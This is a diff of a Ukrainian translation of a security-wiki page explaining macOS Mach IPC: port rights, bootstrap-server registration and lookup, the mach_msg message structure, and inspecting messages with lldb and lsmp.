@@ -1,101 +1,104 @@
-# macOS IPC - Міжпроцесна комунікація
+# <span class="translation-source-anchor" id="macos-ipc---inter-process-communication"></span>macOS IPC - міжпроцесна комунікація
 
 {{#include ../../../../banners/hacktricks-training.md}}
 
-## Mach messaging via Ports
+## <span class="translation-source-anchor" id="mach-messaging-via-ports"></span>Обмін повідомленнями Mach через порти
 
-### Основна інформація
+### <span class="translation-source-anchor" id="basic-information"></span>Основні відомості
 
-Mach використовує **tasks** як **найменшу одиницю** для спільного використання ресурсів, і кожен task може містити **кілька threads**. Ці **tasks і threads відображаються 1:1 на POSIX processes і threads**.
+Mach використовує **задачі** як **найменшу одиницю** спільного використання ресурсів, і кожна задача може містити **кілька потоків**. Ці **задачі та потоки відповідають процесам і потокам POSIX у співвідношенні 1:1**.
 
-Комунікація між tasks відбувається через Mach Inter-Process Communication (IPC), використовуючи односторонні канали зв’язку. **Повідомлення передаються між ports**, які функціонують як **черги повідомлень**, керовані kernel.
+Обмін між задачами відбувається через механізм міжпроцесної комунікації Mach (IPC), який використовує односпрямовані канали зв’язку. **Повідомлення передаються між портами**, які діють як своєрідні **черги повідомлень** під керуванням ядра.
 
-**Port** є **базовим** елементом Mach IPC. Його можна використовувати для **надсилання повідомлень і їх отримання**.
+**Порт** — це **базовий** елемент Mach IPC. Його можна використовувати, щоб **надсилати й отримувати повідомлення**.
 
-Кожен process має **IPC table**, у якій можна знайти **mach ports process**. Ім’я mach port фактично є числом (вказівником на об’єкт kernel).
+Кожен процес має **таблицю IPC**, у якій можна знайти **порти Mach цього процесу**. Ім’я порту Mach насправді є числом (вказівником на об’єкт ядра).
 
-Process також може надіслати ім’я port із певними правами **іншому task**, і kernel зробить так, щоб цей запис з’явився в **IPC table іншого task**.
+Процес також може передати ім’я порту з певними правами **іншій задачі**, і ядро додасть відповідний запис до **таблиці IPC іншої задачі**.
 
-### Port Rights
+### <span class="translation-source-anchor" id="port-rights"></span>Права на порт
 
-Port rights, які визначають, які операції може виконувати task, є ключовими для цієї комунікації. Можливі **port rights** такі ([визначення наведено тут](https://docs.darlinghq.org/internals/macos-specifics/mach-ports.html)):<sup>[[1]](#references)</sup>
+Права на порт визначають, які операції може виконувати задача, і є ключовими для такого обміну. Можливі **права на порт** ([визначення звідси](https://docs.darlinghq.org/internals/macos-specifics/mach-ports.html)):<sup>[[1]](#references)</sup>
 
-- **Receive right**, який дає змогу отримувати повідомлення, надіслані до port. Mach ports є MPSC (multiple-producer, single-consumer) queues, що означає: у всій системі може існувати лише **один receive right для кожного port** (на відміну від pipes, де кілька processes можуть мати file descriptors для кінця читання одного pipe).
-- **Task із Receive** right може отримувати повідомлення та **створювати Send rights**, що дає змогу надсилати повідомлення. Спочатку лише **власний task має Receive right для свого por**t.
-- Якщо власник Receive right **завершується** або знищує його, **send right стає непридатним (dead name).**
-- **Send right**, який дає змогу надсилати повідомлення до port.
-- Send right можна **клонувати**, тому task, що володіє Send right, може клонувати це право та **надати його третьому task**.
-- Зверніть увагу, що **port rights** також можна **передавати** через Mach messages.
-- **Send-once right**, який дає змогу надіслати одне повідомлення до port, після чого зникає.
-- Це право **не можна** **клонувати**, але його можна **перемістити**.
-- **Port set right**, який позначає _port set_, а не окремий port. Виймання повідомлення з port set виймає повідомлення з одного з port, що входять до нього. Port sets можна використовувати для одночасного прослуховування кількох ports, подібно до `select`/`poll`/`epoll`/`kqueue` в Unix.
-- **Dead name**, який не є справжнім port right, а лише заповнювачем. Коли port знищується, усі наявні port rights для цього port перетворюються на dead names.
+- **Право на отримання** дає змогу отримувати повідомлення, надіслані до порту. Порти Mach — це черги MPSC (multiple-producer, single-consumer — багато відправників, один отримувач), а це означає, що в усій системі для кожного порту може існувати лише **одне право на отримання** (на відміну від каналів pipe, де кілька процесів можуть одночасно мати файлові дескриптори кінця одного каналу, призначеного для читання).
+  - **Задача з правом на отримання** може отримувати повідомлення та **створювати права на надсилання**, які дають змогу надсилати повідомлення. Спочатку лише **власна задача має право на отримання для свого порт**у.
+  - Якщо власник права на отримання **завершує роботу** або анулює це право, **право на надсилання стає непридатним (мертвим ім’ям).**
+- **Право на надсилання** дає змогу надсилати повідомлення до порту.
+  - Право на надсилання можна **клонувати**, тож задача, яка ним володіє, може створити його копію та **надати її третій задачі**.
+  - Зверніть увагу, що **права на порт** також можна **передавати** через повідомлення Mach.
+- **Право на одноразове надсилання** дає змогу надіслати до порту одне повідомлення, після чого зникає.
+  - Це право **не можна** **клонувати**, але його можна **перемістити**.
+- **Право на набір портів** позначає _набір портів_, а не окремий порт. Вилучення повідомлення з черги набору портів вилучає повідомлення з одного з портів, що входять до нього. Набори портів можна використовувати для одночасного прослуховування кількох портів, подібно до `select`/`poll`/`epoll`/`kqueue` в Unix.
+- **Мертве ім’я** — це не право на порт, а лише заповнювач. Коли порт знищується, усі наявні права на нього перетворюються на мертві імена.
 
-**Tasks можуть передавати SEND rights іншим**, дозволяючи їм надсилати повідомлення у відповідь. **SEND rights також можна клонувати, тому task може дублювати це право та передати його третьому task**. Це, разом із проміжним process, відомим як **bootstrap server**, забезпечує ефективну комунікацію між tasks.
+**Задачі можуть передавати іншим права SEND**, даючи їм змогу надсилати повідомлення у відповідь. **Права SEND також можна клонувати, тож задача може створити копію права й надати її третій задачі**. Це разом із процесом-посередником, відомим як **bootstrap-сервер**, забезпечує ефективний обмін між задачами.
 
-### File Ports
+### <span class="translation-source-anchor" id="file-ports"></span>Файлові порти
 
-File ports дають змогу інкапсулювати file descriptors у Mach ports (за допомогою Mach port rights). Можна створити `fileport` із заданого file descriptor за допомогою `fileport_makeport` і створити file descriptor із `fileport` за допомогою `fileport_makefd`.
+Файлові порти дають змогу інкапсулювати файлові дескриптори в портах Mach (за допомогою прав на порт Mach). Можна створити `fileport` із заданого файлового дескриптора за допомогою `fileport_makeport` та створити файловий дескриптор з `fileport` за допомогою `fileport_makefd`.
 
-### Встановлення комунікації
+### <span class="translation-source-anchor" id="встановлення-комунікації"></span><span class="translation-source-anchor" id="establishing-a-communication"></span>Установлення зв’язку
 
-Як зазначалося раніше, можна передавати rights за допомогою Mach messages, однак **неможливо надіслати right, не маючи попередньо right** для надсилання Mach message. Тож як встановлюється перша комунікація?
+Як зазначалося раніше, права можна передавати через повідомлення Mach, однак **неможливо передати право, не маючи вже права** на надсилання повідомлення Mach. То як установлюється перший зв’язок?
 
-Для цього залучається **bootstrap server** (**launchd** у macOS), оскільки **кожен може отримати SEND right до bootstrap server**, тож можна попросити в нього right для надсилання message іншому process:
+Для цього залучається **bootstrap-сервер** (**launchd** у mac): **кожен може отримати право SEND на bootstrap-сервер**, тому в нього можна запросити право надіслати повідомлення іншому процесу:
 
-1. Task **A** створює **новий port**, отримуючи **RECEIVE right** для нього.
-2. Task **A**, будучи власником RECEIVE right, **генерує SEND right для port**.
-3. Task **A** встановлює **з’єднання** з **bootstrap server** і **надсилає йому SEND right** для port, який він створив на початку.
-- Пам’ятайте, що кожен може отримати SEND right до bootstrap server.
-4. Task A надсилає `bootstrap_register` message до bootstrap server, щоб **пов’язати заданий port з іменем**, наприклад `com.apple.taska`
-5. Task **B** взаємодіє з **bootstrap server**, щоб виконати bootstrap **lookup** імені **service** (`bootstrap_lookup`). Щоб bootstrap server міг відповісти, task B надсилає йому **SEND right до port, який він попередньо створив**, усередині lookup message. Якщо lookup успішний, **server дублює SEND right**, отриманий від Task A, і **передає його Task B**.
-- Пам’ятайте, що кожен може отримати SEND right до bootstrap server.
-6. Маючи цей SEND right, **Task B** може **надсилати** **message** **Task A**.
-7. Для двонапрямної комунікації зазвичай task **B** створює новий port із **RECEIVE** right і **SEND** right та передає **SEND right Task A**, щоб той міг надсилати messages TASK B (двонапрямна комунікація).
+1. Задача **A** створює **новий порт**, отримуючи **право RECEIVE** на нього.
+2. Задача **A**, яка є власником права RECEIVE, **створює право SEND для порту**.
+3. Задача **A** установлює **з’єднання** з **bootstrap-сервером** і **передає йому право SEND** для порту, створеного на початку.
+   - Пам’ятайте, що кожен може отримати право SEND на bootstrap-сервер.
+4. Задача A надсилає bootstrap-серверу повідомлення `bootstrap_register`, щоб **пов’язати заданий порт з іменем**, наприклад `com.apple.taska`
+5. Задача **B** звертається до **bootstrap-сервера**, щоб виконати **пошук сервісу** за іменем (`bootstrap_lookup`). Щоб bootstrap-сервер міг відповісти, задача B передає йому **право SEND на порт, який вона створила раніше**, у повідомленні пошуку. Якщо пошук успішний, **сервер дублює право SEND**, отримане від задачі A, і **передає його задачі B**.
+   - Пам’ятайте, що кожен може отримати право SEND на bootstrap-сервер.
+6. Маючи це право SEND, **задача B** може **надіслати** **повідомлення** **задачі A**.
+7. Для двостороннього зв’язку задача **B** зазвичай створює новий порт із правом **RECEIVE** та правом **SEND**, а потім надає **право SEND задачі A**, щоб та могла надсилати повідомлення ЗАДАЧІ B (двосторонній зв’язок).
 
-Bootstrap server **не може автентифікувати** ім’я service, заявлене task. Це означає, що **task** потенційно може **видати себе за будь-який system task**, наприклад неправдиво **заявити ім’я authorization service**, а потім схвалювати кожен request.
+Bootstrap-сервер **не може перевірити справжність** імені сервісу, на яке претендує задача. Це означає, що **задача** потенційно може **видавати себе за будь-яку системну задачу**, наприклад неправдиво **заявити, що має ім’я сервісу авторизації**, а потім схвалювати кожен запит.
 
-Потім Apple зберігає **імена services, наданих системою**, у безпечних configuration files, розташованих у **SIP-protected** directories: `/System/Library/LaunchDaemons` і `/System/Library/LaunchAgents`. Поруч із кожним іменем service також зберігається **пов’язаний binary**. Bootstrap server створює та утримує **RECEIVE right для кожного з цих імен services**.
+Тому Apple зберігає **імена сервісів, що постачаються із системою**, у захищених конфігураційних файлах, розташованих у каталогах **під захистом SIP**: `/System/Library/LaunchDaemons` і `/System/Library/LaunchAgents`. Разом з іменем кожного сервісу **також зберігається пов’язаний із ним виконуваний файл**. Bootstrap-сервер створює та утримує **право RECEIVE для кожного з цих імен сервісів**.
 
-Для цих predefined services **процес lookup дещо відрізняється**. Коли виконується lookup імені service, launchd динамічно запускає service. Новий workflow такий:
+Для цих попередньо визначених сервісів **процес пошуку дещо відрізняється**. Коли виконується пошук за іменем сервісу, launchd динамічно запускає сервіс. Новий порядок дій такий:
 
-- Task **B** ініціює bootstrap **lookup** імені service.
-- **launchd** перевіряє, чи запущений task, і, якщо ні, **запускає** його.
-- Task **A** (service) виконує **bootstrap check-in** (`bootstrap_check_in()`). Тут **bootstrap** server створює SEND right, зберігає його та **передає RECEIVE right Task A**.
-- launchd дублює **SEND right і надсилає його Task B**.
-- **Task B** створює новий port із **RECEIVE** right і **SEND** right та передає **SEND right Task A** (svc), щоб той міг надсилати messages TASK B (двонапрямна комунікація).
+- Задача **B** ініціює **пошук** за іменем сервісу через bootstrap-сервер.
+- **launchd** перевіряє, чи запущена задача, і, якщо ні, **запускає** її.
+- Задача **A** (сервіс) виконує **реєстрацію в bootstrap-сервері** (`bootstrap_check_in()`). На цьому етапі **bootstrap**-сервер створює право SEND, зберігає його та **передає право RECEIVE задачі A**.
+- launchd дублює **право SEND і надсилає його задачі B**.
+- Задача **B** створює новий порт із правом **RECEIVE** та правом **SEND**, а потім надає **право SEND задачі A** (сервісу), щоб та могла надсилати повідомлення ЗАДАЧІ B (двосторонній зв’язок).
 
-Однак цей процес застосовується лише до predefined system tasks. Non-system tasks і далі працюють як описано спочатку, що потенційно може уможливити impersonation.
+Однак цей процес застосовується лише до попередньо визначених системних задач. Несистемні задачі й надалі працюють так, як було описано спочатку, що потенційно може дозволити видавати себе за іншу задачу.
 
 > [!CAUTION]
-> Тому launchd ніколи не повинен аварійно завершуватися, інакше аварійно завершиться вся система.
+> Тому launchd у жодному разі не має аварійно завершувати роботу, інакше аварійно завершиться робота всієї системи.
 
-### A Mach Message
+### <span class="translation-source-anchor" id="a-mach-message"></span>Повідомлення Mach
 
-[Find more info here](https://sector7.computest.nl/post/2023-10-xpc-audit-token-spoofing/)<sup>[[4]](#references)</sup>
+[Докладніша інформація тут](https://sector7.computest.nl/post/2023-10-xpc-audit-token-spoofing/)<sup>[[4]](#references)</sup>
 
-Функція `mach_msg`, по суті system call, використовується для надсилання та отримання Mach messages. Функція потребує message, яке потрібно надіслати, як першого аргументу. Це message має починатися зі структури `mach_msg_header_t`, після якої міститься фактичний вміст message. Структура визначається так:
+Функція `mach_msg`, яка, по суті, є системним викликом, використовується для надсилання й отримання повідомлень Mach. Першим аргументом функції має бути повідомлення, яке потрібно надіслати. Це повідомлення має починатися зі структури `mach_msg_header_t`, після якої йде власне вміст повідомлення. Структуру визначено так:
+
 ```c
 typedef struct {
-mach_msg_bits_t               msgh_bits;
-mach_msg_size_t               msgh_size;
-mach_port_t                   msgh_remote_port;
-mach_port_t                   msgh_local_port;
-mach_port_name_t              msgh_voucher_port;
-mach_msg_id_t                 msgh_id;
+	mach_msg_bits_t               msgh_bits;
+	mach_msg_size_t               msgh_size;
+	mach_port_t                   msgh_remote_port;
+	mach_port_t                   msgh_local_port;
+	mach_port_name_t              msgh_voucher_port;
+	mach_msg_id_t                 msgh_id;
 } mach_msg_header_t;
 ```
-Процеси, що мають _**receive right**_, можуть отримувати повідомлення через Mach-порт. Водночас **відправникам** надається _**send**_ або _**send-once right**_. **send-once right** призначене виключно для надсилання одного повідомлення, після чого стає недійсним.<sup>[[11]](#references)</sup>
 
-Початкове поле **`msgh_bits`** є бітовою картою:
+Процеси, що мають _**право на отримання**_, можуть отримувати повідомлення через порт Mach. Натомість **відправникам** надається _**право на надсилання**_ або _**право на одноразове надсилання**_. Право на одноразове надсилання дає змогу надіслати лише одне повідомлення, після чого стає недійсним.<sup>[[11]](#references)</sup>
 
-- Перший біт (найбільш значущий) використовується для позначення того, що повідомлення є складним (докладніше про це нижче)
-- 3-й і 4-й біти використовуються kernel
-- **5 найменш значущих бітів 2-го байта** можуть використовуватися для **voucher**: іншого типу порту для надсилання комбінацій ключ/значення.
-- **5 найменш значущих бітів 3-го байта** можуть використовуватися для **local port**
-- **5 найменш значущих бітів 4-го байта** можуть використовуватися для **remote port**
+Початкове поле **`msgh_bits`** є бітовою маскою:
 
-Типи, які можна вказати у voucher, local і remote ports, наведено в [**mach/message.h**](https://opensource.apple.com/source/xnu/xnu-7195.81.3/osfmk/mach/message.h.auto.html):<sup>[[5]](#references)</sup>
+- Перший біт (найстарший) вказує, що повідомлення є складним (докладніше про це нижче)
+- Третій і четвертий біти використовує ядро
+- **5 молодших бітів 2-го байта** можна використовувати для **voucher** — іншого типу порту для надсилання комбінацій ключів і значень.
+- **5 молодших бітів 3-го байта** можна використовувати для **локального порту**
+- **5 молодших бітів 4-го байта** можна використовувати для **віддаленого порту**
+
+Типи, які можна вказати для voucher, локального та віддаленого портів (із [**mach/message.h**](https://opensource.apple.com/source/xnu/xnu-7195.81.3/osfmk/mach/message.h.auto.html)):<sup>[[5]](#references)</sup>
+
 ```c
 #define MACH_MSG_TYPE_MOVE_RECEIVE      16      /* Must hold receive right */
 #define MACH_MSG_TYPE_MOVE_SEND         17      /* Must hold send right(s) */
@@ -108,32 +111,34 @@ mach_msg_id_t                 msgh_id;
 #define MACH_MSG_TYPE_DISPOSE_SEND      25      /* must hold send right(s) */
 #define MACH_MSG_TYPE_DISPOSE_SEND_ONCE 26      /* must hold sendonce right */
 ```
-Наприклад, `MACH_MSG_TYPE_MAKE_SEND_ONCE` можна використовувати, щоб **вказати**, що для цього порту слід отримати та передати **send-once** **right**. Також можна вказати `MACH_PORT_NULL`, щоб запобігти можливості одержувача відповісти.
 
-Щоб забезпечити просту **двонапрямлену комунікацію**, процес може вказати **mach port** у **заголовку** mach **повідомлення**, який називається _портом відповіді_ (**`msgh_local_port`**), куди **отримувач** повідомлення може **надіслати відповідь** на це повідомлення.
+Наприклад, `MACH_MSG_TYPE_MAKE_SEND_ONCE` можна використати, щоб **вказати**, що для цього порту слід створити й передати **право** **одноразового надсилання**. Також можна вказати `MACH_PORT_NULL`, щоб позбавити одержувача можливості відповісти.
+
+Щоб забезпечити простий **двосторонній зв’язок**, процес може вказати **порт Mach** у **заголовку повідомлення** Mach — _порт відповіді_ (**`msgh_local_port`**), через який **одержувач** повідомлення може **надіслати відповідь** на нього.
 
 > [!TIP]
-> Зверніть увагу, що цей тип двонапрямленої комунікації використовується в повідомленнях XPC, які очікують на відповідь (`xpc_connection_send_message_with_reply` і `xpc_connection_send_message_with_reply_sync`). Але **зазвичай створюються різні порти**, як пояснювалося раніше, для створення двонапрямленої комунікації.
+> Зауважте, що такий двосторонній зв’язок використовується в повідомленнях XPC, на які очікується відповідь (`xpc_connection_send_message_with_reply` і `xpc_connection_send_message_with_reply_sync`). Але, як пояснювалося раніше, для двостороннього зв’язку **зазвичай створюють різні порти**.
 
 Інші поля заголовка повідомлення:
 
 - `msgh_size`: розмір усього пакета.
 - `msgh_remote_port`: порт, через який надсилається це повідомлення.
-- `msgh_voucher_port`: [mach vouchers](https://robert.sesek.com/2023/6/mach_vouchers.html).
-- `msgh_id`: ID цього повідомлення, який інтерпретується отримувачем.
+- `msgh_voucher_port`: [ваучери Mach](https://robert.sesek.com/2023/6/mach_vouchers.html).
+- `msgh_id`: ідентифікатор цього повідомлення, який інтерпретує одержувач.
 
 > [!CAUTION]
-> Зверніть увагу, що **mach messages надсилаються через `mach port`**, який є вбудованим у ядро mach каналом комунікації з **одним отримувачем** і **кількома відправниками**. **Кілька процесів** можуть **надсилати повідомлення** до mach port, але в будь-який момент лише **один процес може читати** з нього.
+> Зауважте, що **повідомлення Mach надсилаються через `mach port`** — вбудований у ядро Mach канал зв’язку з **одним одержувачем** і **кількома відправниками**. **Кілька процесів** можуть **надсилати повідомлення** до порту Mach, але в кожен момент часу з нього може **читати лише один процес**.
 
-Повідомлення формуються із заголовка **`mach_msg_header_t`**, за яким ідуть **тіло** та **трейлер** (якщо є); воно також може надавати дозвіл відповісти на нього. У таких випадках ядру потрібно лише передати повідомлення від одного task до іншого.
+Повідомлення складаються із заголовка **`mach_msg_header_t`**, за яким ідуть **тіло** й **трейлер** (якщо він є); повідомлення також може надавати право відповісти на нього. У таких випадках ядру потрібно лише передати повідомлення від одного завдання іншому.
 
-**Трейлер** — це **інформація, додана до повідомлення ядром** (її не може встановити користувач), яку можна запросити під час отримання повідомлення за допомогою прапорців `MACH_RCV_TRAILER_<trailer_opt>` (можна запитати різну інформацію).
+**Трейлер** — це **інформація, яку ядро додає до повідомлення** (користувач не може її встановити). Її можна запросити під час отримання повідомлення за допомогою прапорців `MACH_RCV_TRAILER_<trailer_opt>` (можна запитувати різні відомості).
 
-#### Складні повідомлення
+#### <span class="translation-source-anchor" id="complex-messages"></span>Складні повідомлення
 
-Однак існують інші, більш **складні** повідомлення, наприклад ті, що передають додаткові port rights або спільно використовують пам'ять, у яких ядру також потрібно передати ці об'єкти одержувачу. У таких випадках старший біт заголовка `msgh_bits` встановлено.
+Однак існують і **складніші** повідомлення, наприклад ті, що передають додаткові права на порти або надають спільний доступ до пам’яті. У таких випадках ядро також має передати ці об’єкти одержувачу. Для цього встановлюється старший біт поля заголовка `msgh_bits`.
 
-Можливі дескриптори для передачі визначені в [**`mach/message.h`**](https://opensource.apple.com/source/xnu/xnu-7195.81.3/osfmk/mach/message.h.auto.html):<sup>[[5]](#references)</sup>
+Можливі дескриптори для передавання визначено в [**`mach/message.h`**](https://opensource.apple.com/source/xnu/xnu-7195.81.3/osfmk/mach/message.h.auto.html):<sup>[[5]](#references)</sup>
+
 ```c
 #define MACH_MSG_PORT_DESCRIPTOR                0
 #define MACH_MSG_OOL_DESCRIPTOR                 1
@@ -144,39 +149,40 @@ mach_msg_id_t                 msgh_id;
 #pragma pack(push, 4)
 
 typedef struct{
-natural_t                     pad1;
-mach_msg_size_t               pad2;
-unsigned int                  pad3 : 24;
-mach_msg_descriptor_type_t    type : 8;
+	natural_t                     pad1;
+	mach_msg_size_t               pad2;
+	unsigned int                  pad3 : 24;
+	mach_msg_descriptor_type_t    type : 8;
 } mach_msg_type_descriptor_t;
 ```
-У 32-бітному режимі всі дескриптори мають розмір 12 B, а тип дескриптора міститься в одинадцятому. У 64-бітному режимі розміри відрізняються.
+
+У 32-бітних системах усі дескриптори мають розмір 12 байтів, а тип дескриптора міститься в 11-му байті. У 64-бітних системах їхні розміри різняться.
 
 > [!CAUTION]
-> Ядро копіює дескриптори з одного завдання в інше, але спочатку **створює копію в пам’яті ядра**. Цю техніку, відому як "Feng Shui", використовували в кількох експлойтах, щоб змусити **ядро копіювати дані у свою пам’ять**, коли процес надсилає дескриптори сам собі. Потім процес може отримати повідомлення (ядро звільнить їх).
+> Ядро скопіює дескриптори з одного завдання до іншого, але спочатку **створить копію в пам’яті ядра**. Цей прийом, відомий як «Feng Shui», використовували в кількох експлойтах, щоб змусити **ядро копіювати дані у власній пам’яті**: для цього процес надсилає дескриптори самому собі. Потім процес може отримати повідомлення (ядро звільнить їх).
 >
-> Також можна **надсилати права на порти вразливому процесу**, і права на порти просто з’являться в процесі (навіть якщо він ними не обробляє).
+> Також можна **надіслати права на порт вразливому процесу**, і ці права просто з’являться в ньому (навіть якщо він їх не обробляє).
 
-### Mac Ports APIs
+### <span class="translation-source-anchor" id="mac-ports-apis"></span>API портів Mac
 
-Зверніть увагу, що порти пов’язані з простором імен завдання, тому для створення або пошуку порту також запитується простір імен завдання (докладніше в `mach/mach_port.h`):<sup>[[6]](#references)</sup>
+Зверніть увагу, що порти пов’язані з простором імен завдання, тому під час створення або пошуку порту також виконується запит до цього простору імен (докладніше в `mach/mach_port.h`):<sup>[[6]](#references)</sup>
 
 - **`mach_port_allocate` | `mach_port_construct`**: **Створити** порт.
-- `mach_port_allocate` також може створити **port set**: право отримання для групи портів. Щоразу, коли надходить повідомлення, вказується порт, з якого воно надійшло.
-- `mach_port_allocate_name`: Змінити ім’я порту (за замовчуванням 32-бітне ціле число)
-- `mach_port_names`: Отримати імена портів цільового об’єкта
+  - `mach_port_allocate` також може створити **набір портів**: право на отримання повідомлень через групу портів. Щоразу під час отримання повідомлення вказується порт, з якого воно надійшло.
+- `mach_port_allocate_name`: Змінити ім’я порту (за замовчуванням — 32-бітне ціле число)
+- `mach_port_names`: Отримати імена портів цільового завдання
 - `mach_port_type`: Отримати права завдання щодо імені
-- `mach_port_rename`: Перейменувати порт (як dup2 для FD)
+- `mach_port_rename`: Перейменувати порт (подібно до dup2 для файлових дескрипторів)
 - `mach_port_allocate`: Виділити новий RECEIVE, PORT_SET або DEAD_NAME
-- `mach_port_insert_right`: Створити нове право в порту, для якого ви маєте RECEIVE
+- `mach_port_insert_right`: Створити нове право на порт, для якого у вас є RECEIVE
 - `mach_port_...`
-- **`mach_msg`** | **`mach_msg_overwrite`**: Функції, що використовуються для **надсилання й отримання mach-повідомлень**. Версія overwrite дає змогу вказати інший буфер для отримання повідомлення (інша версія просто повторно використовує його).
+- **`mach_msg`** | **`mach_msg_overwrite`**: Функції, які використовують для **надсилання й отримання повідомлень Mach**. Версія з перезаписом дає змогу вказати інший буфер для отримання повідомлення (інша версія просто повторно використовує той самий буфер).
 
-### Debug mach_msg
+### <span class="translation-source-anchor" id="debug-mach_msg"></span>Налагодження mach_msg
 
-Оскільки функції **`mach_msg`** і **`mach_msg_overwrite`** використовуються для надсилання й отримання повідомлень, встановлення breakpoint на них дасть змогу перевіряти надіслані й отримані повідомлення.
+Оскільки функції **`mach_msg`** і **`mach_msg_overwrite`** використовують для надсилання й отримання повідомлень, точка зупинки на них дасть змогу переглядати надіслані й отримані повідомлення.
 
-Наприклад, почніть debugging будь-якого застосунку, який можна debug-ити, оскільки він завантажить **`libSystem.B`, що використовуватиме цю функцію**.
+Наприклад, почніть налагоджувати будь-яку програму, яку можете налагоджувати: вона завантажить **`libSystem.B`, що використовуватиме цю функцію**.
 
 <pre class="language-armasm"><code class="lang-armasm"><strong>(lldb) b mach_msg
 </strong>Breakpoint 1: where = libsystem_kernel.dylib`mach_msg, address = 0x00000001803f6c20
@@ -184,51 +190,56 @@ mach_msg_descriptor_type_t    type : 8;
 </strong>Process 71019 launched: '/Users/carlospolop/Desktop/sandboxedapp/SandboxedShellAppDown.app/Contents/MacOS/SandboxedShellApp' (arm64)
 Process 71019 stopped
 * thread #1, queue = 'com.apple.main-thread', stop reason = breakpoint 1.1
-frame #0: 0x0000000181d3ac20 libsystem_kernel.dylib`mach_msg
+    frame #0: 0x0000000181d3ac20 libsystem_kernel.dylib`mach_msg
 libsystem_kernel.dylib`mach_msg:
 ->  0x181d3ac20 <+0>:  pacibsp
-0x181d3ac24 <+4>:  sub    sp, sp, #0x20
-0x181d3ac28 <+8>:  stp    x29, x30, [sp, #0x10]
-0x181d3ac2c <+12>: add    x29, sp, #0x10
+    0x181d3ac24 <+4>:  sub    sp, sp, #0x20
+    0x181d3ac28 <+8>:  stp    x29, x30, [sp, #0x10]
+    0x181d3ac2c <+12>: add    x29, sp, #0x10
 Target 0: (SandboxedShellApp) stopped.
 <strong>(lldb) bt
 </strong>* thread #1, queue = 'com.apple.main-thread', stop reason = breakpoint 1.1
-* frame #0: 0x0000000181d3ac20 libsystem_kernel.dylib`mach_msg
-frame #1: 0x0000000181ac3454 libxpc.dylib`_xpc_pipe_mach_msg + 56
-frame #2: 0x0000000181ac2c8c libxpc.dylib`_xpc_pipe_routine + 388
-frame #3: 0x0000000181a9a710 libxpc.dylib`_xpc_interface_routine + 208
-frame #4: 0x0000000181abbe24 libxpc.dylib`_xpc_init_pid_domain + 348
-frame #5: 0x0000000181abb398 libxpc.dylib`_xpc_uncork_pid_domain_locked + 76
-frame #6: 0x0000000181abbbfc libxpc.dylib`_xpc_early_init + 92
-frame #7: 0x0000000181a9583c libxpc.dylib`_libxpc_initializer + 1104
-frame #8: 0x000000018e59e6ac libSystem.B.dylib`libSystem_initializer + 236
-frame #9: 0x0000000181a1d5c8 dyld`invocation function for block in dyld4::Loader::findAndRunAllInitializers(dyld4::RuntimeState&) const::$_0::operator()() const + 168
+  * frame #0: 0x0000000181d3ac20 libsystem_kernel.dylib`mach_msg
+    frame #1: 0x0000000181ac3454 libxpc.dylib`_xpc_pipe_mach_msg + 56
+    frame #2: 0x0000000181ac2c8c libxpc.dylib`_xpc_pipe_routine + 388
+    frame #3: 0x0000000181a9a710 libxpc.dylib`_xpc_interface_routine + 208
+    frame #4: 0x0000000181abbe24 libxpc.dylib`_xpc_init_pid_domain + 348
+    frame #5: 0x0000000181abb398 libxpc.dylib`_xpc_uncork_pid_domain_locked + 76
+    frame #6: 0x0000000181abbbfc libxpc.dylib`_xpc_early_init + 92
+    frame #7: 0x0000000181a9583c libxpc.dylib`_libxpc_initializer + 1104
+    frame #8: 0x000000018e59e6ac libSystem.B.dylib`libSystem_initializer + 236
+    frame #9: 0x0000000181a1d5c8 dyld`invocation function for block in dyld4::Loader::findAndRunAllInitializers(dyld4::RuntimeState&) const::$_0::operator()() const + 168
 </code></pre>
 
-Щоб отримати аргументи **`mach_msg`**, перевірте регістри. Це аргументи (з [mach/message.h](https://opensource.apple.com/source/xnu/xnu-7195.81.3/osfmk/mach/message.h.auto.html)):
+Щоб отримати аргументи **`mach_msg`**, перевірте регістри. Ось ці аргументи (з [mach/message.h](https://opensource.apple.com/source/xnu/xnu-7195.81.3/osfmk/mach/message.h.auto.html)):
+
 ```c
 __WATCHOS_PROHIBITED __TVOS_PROHIBITED
 extern mach_msg_return_t        mach_msg(
-mach_msg_header_t *msg,
-mach_msg_option_t option,
-mach_msg_size_t send_size,
-mach_msg_size_t rcv_size,
-mach_port_name_t rcv_name,
-mach_msg_timeout_t timeout,
-mach_port_name_t notify);
+	mach_msg_header_t *msg,
+	mach_msg_option_t option,
+	mach_msg_size_t send_size,
+	mach_msg_size_t rcv_size,
+	mach_port_name_t rcv_name,
+	mach_msg_timeout_t timeout,
+	mach_port_name_t notify);
 ```
+
 Отримайте значення з реєстрів:
+
 ```armasm
 reg read $x0 $x1 $x2 $x3 $x4 $x5 $x6
-x0 = 0x0000000124e04ce8 ;mach_msg_header_t (*msg)
-x1 = 0x0000000003114207 ;mach_msg_option_t (option)
-x2 = 0x0000000000000388 ;mach_msg_size_t (send_size)
-x3 = 0x0000000000000388 ;mach_msg_size_t (rcv_size)
-x4 = 0x0000000000001f03 ;mach_port_name_t (rcv_name)
-x5 = 0x0000000000000000 ;mach_msg_timeout_t (timeout)
-x6 = 0x0000000000000000 ;mach_port_name_t (notify)
+      x0 = 0x0000000124e04ce8 ;mach_msg_header_t (*msg)
+      x1 = 0x0000000003114207 ;mach_msg_option_t (option)
+      x2 = 0x0000000000000388 ;mach_msg_size_t (send_size)
+      x3 = 0x0000000000000388 ;mach_msg_size_t (rcv_size)
+      x4 = 0x0000000000001f03 ;mach_port_name_t (rcv_name)
+      x5 = 0x0000000000000000 ;mach_msg_timeout_t (timeout)
+      x6 = 0x0000000000000000 ;mach_port_name_t (notify)
 ```
-Перевірте заголовок повідомлення, перевіривши перший аргумент:
+
+Перевірте заголовок повідомлення, звіривши перший аргумент:
+
 ```armasm
 (lldb) x/6w $x0
 0x124e04ce8: 0x00131513 0x00000388 0x00000807 0x00001f03
@@ -241,15 +252,17 @@ x6 = 0x0000000000000000 ;mach_port_name_t (notify)
 ; 0x00000b07 -> mach_port_name_t (msgh_voucher_port)
 ; 0x40000322 -> mach_msg_id_t (msgh_id)
 ```
-Такий тип `mach_msg_bits_t` дуже поширений для дозволу відповіді.
 
-### Перерахування портів
+Такий тип `mach_msg_bits_t` дуже поширений, оскільки дає змогу надіслати відповідь.
+
+### <span class="translation-source-anchor" id="перерахування-портів"></span><span class="translation-source-anchor" id="enumerate-ports"></span>Перелічення портів
+
 ```bash
 lsmp -p <pid>
 
 sudo lsmp -p 1
 Process (1) : launchd
